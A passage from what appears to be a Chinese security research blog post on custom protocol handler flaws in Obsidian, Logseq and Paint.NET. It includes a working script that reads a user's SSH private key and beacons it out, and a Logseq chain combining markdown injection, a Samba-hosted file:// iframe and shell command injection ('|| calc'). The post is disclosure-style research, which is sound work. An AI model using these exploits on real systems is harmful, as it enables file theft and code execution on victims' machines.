+            <span class="nx">noframe</span> <span class="o">=</span> <span class="kc">true</span><span class="p">;</span>
+        <span class="p">}</span>
+    <span class="p">}</span>
+
+    <span class="c1">// Don't allow iframes from different origins to access local files</span>
+    <span class="kd">let</span> <span class="nx">referrer</span> <span class="o">=</span> <span class="nx">req</span><span class="p">.</span><span class="nx">referrer</span><span class="p">;</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">referrer</span> <span class="o">&amp;&amp;</span> <span class="nx">referrer</span><span class="p">.</span><span class="nx">indexOf</span><span class="p">(</span><span class="nx">PROTOCOL</span><span class="p">)</span> <span class="o">!==</span> <span class="mi">0</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nx">noframe</span> <span class="o">=</span> <span class="kc">true</span><span class="p">;</span>
+        <span class="nx">url</span> <span class="o">=</span> <span class="dl">''</span><span class="p">;</span>
+    <span class="p">}</span>
+
+    <span class="kd">let</span> <span class="nx">headers</span> <span class="o">=</span> <span class="p">{};</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nx">noframe</span><span class="p">)</span> <span class="p">{</span>
+        <span class="nx">headers</span><span class="p">[</span><span class="dl">'</span><span class="s1">X-Frame-Options</span><span class="dl">'</span><span class="p">]</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">DENY</span><span class="dl">'</span><span class="p">;</span>
+    <span class="p">}</span>
+    <span class="nx">callback</span><span class="p">({</span> <span class="na">path</span><span class="p">:</span> <span class="nx">url</span><span class="p">,</span> <span class="nx">headers</span> <span class="p">});</span>
+<span class="p">});</span>
+</code></pre></div></div>
+
+<p>其中 <code class="language-plaintext highlighter-rouge">APP_URL_ROOT</code> 和 <code class="language-plaintext highlighter-rouge">FILE_ROOT</code> 分別是 <code class="language-plaintext highlighter-rouge">app://obsidian.md/</code> 和 <code class="language-plaintext highlighter-rouge">app://local/</code>。簡單來說 <code class="language-plaintext highlighter-rouge">app://obsidian.md/</code> 是為了讓 Obsidian 讀取它自己的一些資源檔案的，而 <code class="language-plaintext highlighter-rouge">app://local/</code> 是為了讀取任意 local file 的(但禁止了 UNC Path)。</p>
+
+<p>但這邊有個很大的問題，就是 Electron 似乎預設就會給這種自訂的 protocol 的 response 加上 <code class="language-plaintext highlighter-rouge">Access-Control-Allow-Origin: *</code>，而同時我們又能在 Obsidian 中載入任何 iframe，那不就代表可以從網站上直接 fetch 任何 local 檔案的意思嗎?</p>
+
+<p>實際上操作起來會發現 <code class="language-plaintext highlighter-rouge">fetch</code> 說它不支援這種 custom protocol，但舊式的 <code class="language-plaintext highlighter-rouge">XMLHttpRequest</code> 完全沒有問題，所以這樣可以達成任意讀檔。例如下面這個展現了在已知 username 的情況下去讀 <code class="language-plaintext highlighter-rouge">id_rsa</code>:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;script&gt;</span>
+    <span class="k">if</span> <span class="p">(</span><span class="nb">navigator</span><span class="p">.</span><span class="nx">userAgent</span><span class="p">.</span><span class="nx">includes</span><span class="p">(</span><span class="dl">'</span><span class="s1">obsidian/</span><span class="dl">'</span><span class="p">))</span> <span class="p">{</span>
+        <span class="kd">const</span> <span class="nx">xhr</span> <span class="o">=</span> <span class="k">new</span> <span class="nx">XMLHttpRequest</span><span class="p">()</span>
+        <span class="nx">xhr</span><span class="p">.</span><span class="nx">onload</span> <span class="o">=</span> <span class="p">()</span> <span class="o">=&gt;</span> <span class="p">{</span>
+            <span class="nx">console</span><span class="p">.</span><span class="nx">log</span><span class="p">(</span><span class="nx">xhr</span><span class="p">.</span><span class="nx">responseText</span><span class="p">)</span>
+            <span class="nb">navigator</span><span class="p">.</span><span class="nx">sendBeacon</span><span class="p">(</span><span class="s2">`</span><span class="p">${</span><span class="nx">location</span><span class="p">.</span><span class="nx">protocol</span><span class="p">}</span><span class="s2">//</span><span class="p">${</span><span class="nx">location</span><span class="p">.</span><span class="nx">host</span><span class="p">}</span><span class="s2">/report`</span><span class="p">,</span> <span class="nx">xhr</span><span class="p">.</span><span class="nx">responseText</span><span class="p">)</span>
+        <span class="p">}</span>
+        <span class="nx">xhr</span><span class="p">.</span><span class="nx">open</span><span class="p">(</span><span class="dl">'</span><span class="s1">GET</span><span class="dl">'</span><span class="p">,</span> <span class="dl">'</span><span class="s1">app://local/C:/Users/maple3142/.ssh/id_rsa</span><span class="dl">'</span><span class="p">)</span>
+        <span class="nx">xhr</span><span class="p">.</span><span class="nx">send</span><span class="p">()</span>
+    <span class="p">}</span> <span class="k">else</span> <span class="p">{</span>
+        <span class="kd">const</span> <span class="nx">html</span> <span class="o">=</span> <span class="s2">`&lt;iframe src="</span><span class="p">${</span><span class="nx">location</span><span class="p">.</span><span class="nx">href</span><span class="p">}</span><span class="s2">"&gt;&lt;/iframe&gt;`</span>
+        <span class="nx">location</span> <span class="o">=</span> <span class="dl">'</span><span class="s1">obsidian://new?content=</span><span class="dl">'</span> <span class="o">+</span> <span class="nb">encodeURIComponent</span><span class="p">(</span><span class="nx">html</span><span class="p">)</span>
+    <span class="p">}</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<p>不過這個洞 Obsidian 也在我回報後也在版本 <a href="https://obsidian.md/changelog/2023-05-03-desktop-v1.2.8/">v1.2.8</a> 修好了，它修法也很簡單，就是把 <code class="language-plaintext highlighter-rouge">FILE_ROOT</code> 變成隨機生成的字串而已: <code class="language-plaintext highlighter-rouge">let FILE_ROOT = PROTOCOL + genUid(36) + '/';</code>。</p>
+
+<h4 id="logseq">Logseq</h4>
+
+<p><a href="https://logseq.com/">logseq</a> 也是個基於 Electron 的開源筆記軟體，不過它比較特別的一點是它使用的既非 JavaScript 也非 TypeScript，而是一個能編譯成 JavaScript 的 Lisp 方言 <a href="https://clojurescript.org/">ClojureScript</a>。</p>
+
+<p>雖然使用的語言不一樣，不過一樣是從搜尋 <code class="language-plaintext highlighter-rouge">open-url</code> 之類的關鍵字開始，然後可以找到 <a href="https://github.com/logseq/logseq/blob/1696081bed817c683c03219dee40da4505a02f52/src/electron/electron/core.cljs#L49-L61"><code class="language-plaintext highlighter-rouge">open-url-handler</code></a>，裡面就是判斷如果 protocol 是 <code class="language-plaintext highlighter-rouge">logseq:</code> 則進入 <a href="https://github.com/logseq/logseq/blob/1696081bed817c683c03219dee40da4505a02f52/src/electron/electron/url.cljs#L88-L106"><code class="language-plaintext highlighter-rouge">logseq-url-handler</code></a> 繼續處理。在裡面能找到它會根據 url host 判斷怎麼處理，而其中 <code class="language-plaintext highlighter-rouge">x-callback-url</code> 部分會進入 <a href="https://github.com/logseq/logseq/blob/1696081bed817c683c03219dee40da4505a02f52/src/electron/electron/url.cljs#L61-L86"><code class="language-plaintext highlighter-rouge">x-callback-url-handler</code></a>，裡面唯一的選項就是 pathname 為 <code class="language-plaintext highlighter-rouge">/quickCapture</code> 的操作，並同時接受一些參數。</p>
+
+<p>測試 <code class="language-plaintext highlighter-rouge">logseq://x-callback-url/quickCapture?url=a&amp;title=b&amp;content=**c**</code> 可知它真的會在 logseq 中插入內容，然後再點一下其他地方它就會把這個內容當作 markdown render 出來。或是使用 <code class="language-plaintext highlighter-rouge">logseq://x-callback-url/quickCapture?url=a&amp;title=b&amp;content=**c**&amp;append=false&amp;page=peko</code> 就會在名稱為 <code class="language-plaintext highlighter-rouge">peko</code> 的這個頁面中插入內容，但不會開啟那個目標頁面。只有在使用者自己點開那個頁面時才會 render，這個在利用時比較能隱藏 payload。</p>
+
+<p>現在既然能插入 markdown 了，想找的自然是能不能 XSS。找一下可以找到這個 <a href="https://github.com/logseq/logseq/blob/1696081bed817c683c03219dee40da4505a02f52/src/main/frontend/security.cljs#L5-L7">DOMPurify config</a>:</p>
+
+<div class="language-clojure highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">(</span><span class="k">def</span><span class="w"> </span><span class="n">sanitization-options</span><span class="w"> </span><span class="p">(</span><span class="nf">clj-&gt;js</span><span class="w"> </span><span class="p">{</span><span class="no">:ADD_TAGS</span><span class="w"> </span><span class="p">[</span><span class="s">"iframe"</span><span class="p">]</span><span class="w">
+                                    </span><span class="no">:ADD_ATTR</span><span class="w"> </span><span class="p">[</span><span class="s">"is"</span><span class="p">]</span><span class="w">
+                                    </span><span class="no">:ALLOW_UNKNOWN_PROTOCOLS</span><span class="w"> </span><span class="n">true</span><span class="w"> </span><span class="p">}))</span><span class="w">
+</span></code></pre></div></div>
+
+<p>可知它一樣允許 iframe，也一樣有支援任何未知的 protocol 作為 src/href 等 attributes 的值，這個部分直接看 <a href="https://github.com/cure53/DOMPurify/blob/5e24d1ffc86141b82a5468909a52d50cdbd2f949/src/purify.js#L1168-L1173">DOMPurify</a> 可知它在此時允許的是任何 <code class="language-plaintext highlighter-rouge">data:</code> 和 <code class="language-plaintext highlighter-rouge">javascript:</code> 之外的 url。例如 <code class="language-plaintext highlighter-rouge">&lt;iframe src="file://C:/Users/.../Downloads/xxx.html"&gt;</code> 這種是可以過的。</p>
+
+<p>同時使用 DevTools 檢查一下可知 logseq 的 renderer 也是使用 <code class="language-plaintext highlighter-rouge">file://</code> 去載入 resources 中的 html 的，這邊和前面 Obsidian 使用 <code class="language-plaintext highlighter-rouge">app://obsidian.md/index.html</code> 這種做法很不一樣，在這種情況下是能造成安全問題的。</p>
+
+<p>這邊的問題在於 Chromium 和 Electron 在處理 <code class="language-plaintext highlighter-rouge">file://</code> 這種 protocol 的時候在處理 origin 上有個很大的不同。前者對於 <code class="language-plaintext highlighter-rouge">file://</code> 載入的檔案一律是給它一個獨立的 opaque origin (<code class="language-plaintext highlighter-rouge">window.origin === 'null'</code>)，而兩個不同檔案所代表的 opaque origin 是不同的 origin，所以會被 Same-origin policy 所隔離。然而 Electron 對於 <code class="language-plaintext highlighter-rouge">file://</code> 載入的檔案一律是給 <code class="language-plaintext highlighter-rouge">window.origin === 'file://'</code>，也就是說組成 origin 的 tuple 是 <code class="language-plaintext highlighter-rouge">('file://', null, null, null)</code>，因此<strong>任兩個 <code class="language-plaintext highlighter-rouge">file://</code> 載入的頁面在 Electron 中是 same-origin 的</strong>。</p>
+
+<blockquote>
+  <p>不清楚 origin 到底是什麼的可以閱讀<a href="https://blog.huli.tw/2022/01/16/same-site-to-same-origin-document-domain/">忍術！把 same site 變 same origin 之術！</a></p>
+</blockquote>
+
+<p>這邊可以在 local 建立一個 html 去存取 <code class="language-plaintext highlighter-rouge">top.location.href</code>:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;script&gt;</span>
+<span class="nx">alert</span><span class="p">(</span><span class="nx">top</span><span class="p">.</span><span class="nx">location</span><span class="p">.</span><span class="nx">href</span><span class="p">)</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<p>然後在 logseq 中使用 <code class="language-plaintext highlighter-rouge">&lt;iframe src="file://..."&gt;&lt;/iframe&gt;</code> 將它載入進來，會發現它確實能成功。但如果是在 local 建立另一個 html 裡面放 iframe，然後在 Chrome 中開啟的話則會失敗，而 console 會有 error 顯示說這違反了 Same Origin Policy。</p>
+
+<p>因此現在只要能控制 <code class="language-plaintext highlighter-rouge">file://</code> 下某個檔案的內容，就有機會利用這個機制存取到 logseq 所能碰到的一些 IPC 權限了。這邊有一個比較通用的作法是利用現代瀏覽器在<strong>下載檔案時預設不用經過確認</strong>的這個特性，利用瀏覽器強制下載檔案到使用者的 Downloads 資料夾中，此時如果 username 已知則我們也就知道下載的檔案在 file system 上的 path，所以就能透過 <code class="language-plaintext highlighter-rouge">file://</code> 讓它載入進 iframe 中了。不過 username 需要是已知的這部分基本上繞不過，原則上只能用猜的而已。</p>
+
+<p>不過在 Windows 環境下有個更好的解決方案可以不用猜 username，就是利用 UNC Path 去連接 Samba server。例如 <code class="language-plaintext highlighter-rouge">\\1.2.3.4\s\test.html</code> 這個 path 在 Windows 上會讓作業系統去連接 1.2.3.4 的 Samba server，然後嘗試開啟 <code class="language-plaintext highlighter-rouge">s</code> 這個 share 中的 <code class="language-plaintext highlighter-rouge">test.html</code>。而這個 path 在 <code class="language-plaintext highlighter-rouge">file:</code> protocol 的 url 下也能以 <code class="language-plaintext highlighter-rouge">file://1.2.3.4/s/test.html</code> 的形式表達出來。因此我們只要設定一個不用驗證就能登入的 Samba server，然後讓 iframe 去載入它就可以穩定的在 iframe 中以 <code class="language-plaintext highlighter-rouge">file://</code> origin 載入任何可控的內容了。</p>
+
+<p>現在已經能透過 <code class="language-plaintext highlighter-rouge">top</code> 存取了 top window，所以可以看看 logseq 的 <a href="https://github.com/logseq/logseq/blob/888f9b9627ece1a6dea0f24f114caf14bc20876c/src/electron/electron/window.cljs#L37-L49"><code class="language-plaintext highlighter-rouge">webPreferences</code></a>，知道說沒有 <code class="language-plaintext highlighter-rouge">nodeIntegration</code> 但有 <code class="language-plaintext highlighter-rouge">preload</code> 和 <code class="language-plaintext highlighter-rouge">contextIsolation</code>，所以這個情況下的目標是看看 IPC 有沒有什麼能利用的點。</p>
+
+<p>從 <a href="https://github.com/logseq/logseq/blob/888f9b9627ece1a6dea0f24f114caf14bc20876c/resources/js/preload.js">preload.js</a> 可知它會提供一個 <code class="language-plaintext highlighter-rouge">apis</code> 的物件提供類似 <code class="language-plaintext highlighter-rouge">ipcRenderer</code> 的功能，所以基本上任何 <code class="language-plaintext highlighter-rouge">ipcMain</code> 有處理的東西都能碰到。查一下 <code class="language-plaintext highlighter-rouge">ipcMain</code> 可以在<a href="https://github.com/logseq/logseq/blob/888f9b9627ece1a6dea0f24f114caf14bc20876c/src/electron/electron/handler.cljs#L708-L725">這邊</a>找到一個 handle <code class="language-plaintext highlighter-rouge">main</code> channel 的地方 (和 preload 的 <code class="language-plaintext highlighter-rouge">doAction</code> 對應)，它做的事基本上就是根據傳入參數再另外 dispatch 到其他 handler 去。</p>
+
+<p>在同個檔案讀一讀其他的 handler 可看到有個從名字看來就很有趣的 <a href="https://github.com/logseq/logseq/blob/888f9b9627ece1a6dea0f24f114caf14bc20876c/src/electron/electron/handler.cljs#L463-L479"><code class="language-plaintext highlighter-rouge">runCli</code></a>，接受 <code class="language-plaintext highlighter-rouge">command</code> <code class="language-plaintext highlighter-rouge">args</code> 和 <code class="language-plaintext highlighter-rouge">returnResult</code> 三個額外的參數，然後呼叫 <a href="https://github.com/logseq/logseq/blob/888f9b9627ece1a6dea0f24f114caf14bc20876c/src/electron/electron/shell.cljs#L48-L53"><code class="language-plaintext highlighter-rouge">shell/run-command-safely!</code></a> 去執行指令。而這個 <code class="language-plaintext highlighter-rouge">run-command-safely!</code> 在執行指令前會先檢查指令是否存在之後再檢查是否屬於白名單中的指令: <code class="language-plaintext highlighter-rouge">{"git" "pandoc" "ag" "grep" "alda"}</code>。若存在則再呼叫 <a href="https://github.com/logseq/logseq/blob/888f9b9627ece1a6dea0f24f114caf14bc20876c/src/electron/electron/shell.cljs#L23"><code class="language-plaintext highlighter-rouge">run-command!</code></a> 函數執行指令。執行的部分長這樣:</p>
+
+<div class="language-clojure highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="p">(</span><span class="nf">child-process/spawn</span><span class="w"> </span><span class="p">(</span><span class="nb">str</span><span class="w"> </span><span class="n">command</span><span class="w"> </span><span class="s">" "</span><span class="w"> </span><span class="n">args</span><span class="p">)</span><span class="w">
+                     </span><span class="o">#</span><span class="n">js</span><span class="w"> </span><span class="p">[]</span><span class="w">
+                     </span><span class="o">#</span><span class="n">js</span><span class="w"> </span><span class="p">{</span><span class="no">:shell</span><span class="w"> </span><span class="n">true</span><span class="w"> </span><span class="no">:detached</span><span class="w"> </span><span class="n">false</span><span class="p">})</span><span class="w">
+</span></code></pre></div></div>
+
+<p>簡單來說就是直接 concat <code class="language-plaintext highlighter-rouge">command</code> 和 <code class="language-plaintext highlighter-rouge">args</code> 然後讓 shell 執行這條指令，所以白名單其實沒太大的作用，因為直接在 <code class="language-plaintext highlighter-rouge">args</code> 用 command injection 繞過就行了。所以只要從 js 呼叫 <code class="language-plaintext highlighter-rouge">top.apis.doAction(['runCli',{command:'git',args:'|| calc'}])</code> 就能彈出計算機了。</p>
+
+<p>最後在某個 Samba server 上放以下的 html:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;script&gt;</span>
+    <span class="nx">top</span><span class="p">.</span><span class="nx">apis</span><span class="p">.</span><span class="nx">doAction</span><span class="p">([</span><span class="dl">'</span><span class="s1">runCli</span><span class="dl">'</span><span class="p">,{</span><span class="na">command</span><span class="p">:</span><span class="dl">'</span><span class="s1">git</span><span class="dl">'</span><span class="p">,</span><span class="na">args</span><span class="p">:</span><span class="dl">'</span><span class="s1">|| calc</span><span class="dl">'</span><span class="p">}])</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<p>然後另外在某個網頁放以下的 html:</p>
+
+<div class="language-html highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nt">&lt;script&gt;</span>
+    <span class="nx">location</span> <span class="o">=</span>
+        <span class="dl">'</span><span class="s1">logseq://x-callback-url/quickCapture?url=a&amp;title=b&amp;content=</span><span class="dl">'</span> <span class="o">+</span>
+        <span class="nb">encodeURIComponent</span><span class="p">(</span><span class="s2">`&lt;iframe src="file://SAMBA_SERVER_IP/SHARE_NAME/exp.html"&gt;&lt;/iframe&gt;`</span><span class="p">)</span> <span class="o">+</span>
+        <span class="dl">'</span><span class="s1">&amp;page=quick%20capture&amp;append=false</span><span class="dl">'</span>
+<span class="nt">&lt;/script&gt;</span>
+</code></pre></div></div>
+
+<p>之後在某台有裝 git 和 logseq 的 Windows 電腦上瀏覽以上頁面，允許開啟 logseq 後就會在 <code class="language-plaintext highlighter-rouge">card</code> 頁面出現指向 samba server 的 iframe，之後某天使用者只要點開了 <code class="language-plaintext highlighter-rouge">quick capture</code> 頁面就會自動彈出計算機出來。</p>
+
+<p><img src="/assets/img/blog/20261216/1c6eb50d2081a22e41a5df57cdd17ab3.gif" alt="" /></p>
+
+<p>如果不求 payload 的隱蔽性也可以把 <code class="language-plaintext highlighter-rouge">append</code> 改 <code class="language-plaintext highlighter-rouge">true</code>，得到這樣的結果:</p>
+
+<p><img src="/assets/img/blog/20261216/af79774a65d39e342a300dac3ae416fc.gif" alt="" /></p>
+
+<h3 id="非-electron-應用程式">非 Electron 應用程式</h3>
+
+<h4 id="paintnet">Paint.NET</h4>
+
+<p>從這邊開始會介紹一些不是 Electron 的範例來介紹，例如 Paint.NET 就是 Windows 下的一個桌面軟體，基於 .NET 寫成的一個進階版小畫家。用 URLProtocolView 可以看到它有在系統上註冊 <code class="language-plaintext highlighter-rouge">paintdotnet:</code> 的 protocol handler。</p>
+
+<p>Paint.NET 並不是個開源軟體，不過它是 .NET 寫成的，所以可以利用 dnSpy 或是 ILSpy 反編譯看看。在安裝目錄下有很多的 dll 和一個檔案很小的 <code class="language-plaintext highlighter-rouge">paintdotnet.exe</code>，直接把 exe 用 dnSpy 打開只能看到它是個 PE 檔案，什麼程式碼都看不到。在同個資料夾底下還有個相對大的 dll <code class="language-plaintext highlighter-rouge">paintdotnet.dll</code>，用 dnSpy 打開就能看到很多 C# 的 class 了，所以可知它主要的程式都在這個 dll 中。</p>
+
+<p>dnSpy 中在左側 Assembly Explorer 中的 <code class="language-plaintext highlighter-rouge">paintdotnet.dll</code> 上點右鍵 &gt; Go To Entry Point 就能幫你找到 <code class="language-plaintext highlighter-rouge">Main</code> 的位置了。一開始可以看到它會把 protocol handler 傳入的 url prefix strip 之後和一般參數放一起。</p>
+
+<div class="language-csharp highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">// Token: 0x060000A7 RID: 167 RVA: 0x00467720 File Offset: 0x00467720</span>
+<span class="k">private</span> <span class="nf">Program</span><span class="p">(</span><span class="kt">string</span><span class="p">[]</span> <span class="n">args</span><span class="p">)</span>
+<span class="p">{</span>
+    <span class="k">this</span><span class="p">.</span><span class="n">args</span> <span class="p">=</span> <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessArgs</span><span class="p">(</span><span class="n">args</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="c1">// Token: 0x060000A8 RID: 168 RVA: 0x00467734 File Offset: 0x00467734</span>
+<span class="k">private</span> <span class="k">static</span> <span class="kt">string</span><span class="p">[]</span> <span class="nf">ProcessArgs</span><span class="p">(</span><span class="kt">string</span><span class="p">[]</span> <span class="n">args</span><span class="p">)</span>
+<span class="p">{</span>
+    <span class="n">List</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">&gt;</span> <span class="n">newArgs</span> <span class="p">=</span> <span class="k">new</span> <span class="n">List</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">&gt;(</span><span class="n">args</span><span class="p">.</span><span class="n">Length</span><span class="p">);</span>
+    <span class="k">foreach</span> <span class="p">(</span><span class="kt">string</span> <span class="n">arg</span> <span class="k">in</span> <span class="n">args</span><span class="p">)</span>
+    <span class="p">{</span>
+        <span class="k">if</span> <span class="p">(</span><span class="n">arg</span><span class="p">.</span><span class="nf">StartsWith</span><span class="p">(</span><span class="s">"paintdotnet:"</span><span class="p">,</span> <span class="n">StringComparison</span><span class="p">.</span><span class="n">InvariantCultureIgnoreCase</span><span class="p">))</span>
+        <span class="p">{</span>
+            <span class="kt">string</span> <span class="n">unprefixedArg</span> <span class="p">=</span> <span class="n">arg</span><span class="p">.</span><span class="nf">Substring</span><span class="p">(</span><span class="s">"paintdotnet:"</span><span class="p">.</span><span class="n">Length</span><span class="p">);</span>
+            <span class="k">if</span> <span class="p">(!</span><span class="kt">string</span><span class="p">.</span><span class="nf">IsNullOrWhiteSpace</span><span class="p">(</span><span class="n">unprefixedArg</span><span class="p">))</span>
+            <span class="p">{</span>
+                <span class="n">newArgs</span><span class="p">.</span><span class="nf">Add</span><span class="p">(</span><span class="n">unprefixedArg</span><span class="p">);</span>
+            <span class="p">}</span>
+        <span class="p">}</span>
+        <span class="k">else</span>
+        <span class="p">{</span>
+            <span class="n">newArgs</span><span class="p">.</span><span class="nf">Add</span><span class="p">(</span><span class="n">arg</span><span class="p">);</span>
+        <span class="p">}</span>
+    <span class="p">}</span>
+    <span class="k">return</span> <span class="n">newArgs</span><span class="p">.</span><span class="n">ToArrayEx</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">&gt;();</span>
+<span class="p">}</span>
+</code></pre></div></div>
+
+<p>之後到 <code class="language-plaintext highlighter-rouge">Start()</code> 的地方會開始一一處理不同的參數:</p>
+
+<div class="language-csharp highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">public</span> <span class="k">void</span> <span class="nf">Start</span><span class="p">()</span>
+<span class="p">{</span>
+    <span class="kt">string</span><span class="p">[]</span> <span class="n">remainingArgs</span> <span class="p">=</span> <span class="k">this</span><span class="p">.</span><span class="n">args</span><span class="p">;</span>
+    <span class="n">Program</span><span class="p">.</span><span class="nf">InitializeCleanupManager</span><span class="p">();</span>
+    <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessUrlDecodePrefix</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+    <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessSetEnvArgs</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+    <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessAttachDebuggerBanner</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+    <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessWaitOnProcessHandleArg</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+    <span class="k">using</span> <span class="p">(</span><span class="n">Program</span><span class="p">.</span><span class="nf">EnableSystrace</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">))</span>
+    <span class="p">{</span>
+        <span class="n">Program</span><span class="p">.</span><span class="nf">EnableProfileGuidedOptimization</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+        <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessDxgiDebugArg</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+        <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessDirect3D11DebugArg</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+        <span class="n">Program</span><span class="p">.</span><span class="nf">ProcessDirect2DDebugLevelArg</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="k">out</span> <span class="n">remainingArgs</span><span class="p">);</span>
+        <span class="n">Program</span><span class="p">.</span><span class="nf">EnableWpfEnvironmentVariableWorkaround</span><span class="p">();</span>
+        <span class="c1">// ...</span>
+</code></pre></div></div>
+
+<p><code class="language-plaintext highlighter-rouge">ProcessUrlDecodePrefix</code> 就是把所有以 <code class="language-plaintext highlighter-rouge">url:</code> 開頭的參數做 url decode，例如 <code class="language-plaintext highlighter-rouge">url:%2F%22</code> -&gt; <code class="language-plaintext highlighter-rouge">/"</code>。而第二個 <code class="language-plaintext highlighter-rouge">ProcessSetEnvArgs</code> 就很有趣了:</p>
+
+<div class="language-csharp highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">private</span> <span class="k">static</span> <span class="k">void</span> <span class="nf">ProcessSetEnvArgs</span><span class="p">(</span><span class="kt">string</span><span class="p">[]</span> <span class="n">args</span><span class="p">,</span> <span class="p">[</span><span class="nf">Nullable</span><span class="p">(</span><span class="k">new</span> <span class="kt">byte</span><span class="p">[]</span>
+<span class="p">{</span>
+    <span class="m">2</span><span class="p">,</span>
+    <span class="m">1</span>
+<span class="p">})]</span> <span class="p">[</span><span class="nf">NotNullIfNotNull</span><span class="p">(</span><span class="s">"args"</span><span class="p">)]</span> <span class="k">out</span> <span class="kt">string</span><span class="p">[]</span> <span class="n">remainingArgs</span><span class="p">)</span>
+<span class="p">{</span>
+    <span class="n">remainingArgs</span> <span class="p">=</span> <span class="n">args</span><span class="p">;</span>
+    <span class="n">List</span><span class="p">&lt;</span><span class="n">KeyValuePair</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">,</span> <span class="kt">string</span><span class="p">&gt;&gt;</span> <span class="n">environmentVars</span> <span class="p">=</span> <span class="k">null</span><span class="p">;</span>
+    <span class="k">for</span> <span class="p">(;;)</span>
+    <span class="p">{</span>
+        <span class="kt">string</span> <span class="n">setEnvArgArg</span><span class="p">;</span>
+        <span class="n">remainingArgs</span> <span class="p">=</span> <span class="n">Program</span><span class="p">.</span><span class="nf">TryRemoveArg</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">,</span> <span class="s">"/setenv:"</span><span class="p">,</span> <span class="k">out</span> <span class="n">setEnvArgArg</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="n">setEnvArgArg</span> <span class="p">==</span> <span class="k">null</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="k">break</span><span class="p">;</span>
+        <span class="p">}</span>
+        <span class="kt">int</span> <span class="n">separatorIndex</span> <span class="p">=</span> <span class="n">setEnvArgArg</span><span class="p">.</span><span class="nf">IndexOf</span><span class="p">(</span><span class="sc">'='</span><span class="p">,</span> <span class="n">StringComparison</span><span class="p">.</span><span class="n">InvariantCulture</span><span class="p">);</span>
+        <span class="k">if</span> <span class="p">(</span><span class="n">separatorIndex</span> <span class="p">!=</span> <span class="p">-</span><span class="m">1</span><span class="p">)</span>
+        <span class="p">{</span>
+            <span class="kt">string</span> <span class="n">key</span> <span class="p">=</span> <span class="n">setEnvArgArg</span><span class="p">.</span><span class="nf">Substring</span><span class="p">(</span><span class="m">0</span><span class="p">,</span> <span class="n">separatorIndex</span><span class="p">);</span>
+            <span class="kt">string</span> <span class="k">value</span> <span class="p">=</span> <span class="n">setEnvArgArg</span><span class="p">.</span><span class="nf">Substring</span><span class="p">(</span><span class="n">separatorIndex</span> <span class="p">+</span> <span class="m">1</span><span class="p">);</span>
+            <span class="k">if</span> <span class="p">(</span><span class="n">environmentVars</span> <span class="p">==</span> <span class="k">null</span><span class="p">)</span>
+            <span class="p">{</span>
+                <span class="n">environmentVars</span> <span class="p">=</span> <span class="k">new</span> <span class="n">List</span><span class="p">&lt;</span><span class="n">KeyValuePair</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">,</span> <span class="kt">string</span><span class="p">&gt;&gt;();</span>
+            <span class="p">}</span>
+            <span class="n">environmentVars</span><span class="p">.</span><span class="nf">Add</span><span class="p">(</span><span class="k">new</span> <span class="n">KeyValuePair</span><span class="p">&lt;</span><span class="kt">string</span><span class="p">,</span> <span class="kt">string</span><span class="p">&gt;(</span><span class="n">key</span><span class="p">,</span> <span class="k">value</span><span class="p">));</span>
+        <span class="p">}</span>
+    <span class="p">}</span>
+    <span class="k">if</span> <span class="p">(</span><span class="n">environmentVars</span> <span class="p">!=</span> <span class="k">null</span><span class="p">)</span>
+    <span class="p">{</span>
+        <span class="kt">string</span> <span class="n">commandLine</span> <span class="p">=</span> <span class="n">ProcessUtil</span><span class="p">.</span><span class="nf">CreateCommandLineFromArgs</span><span class="p">(</span><span class="n">remainingArgs</span><span class="p">);</span>
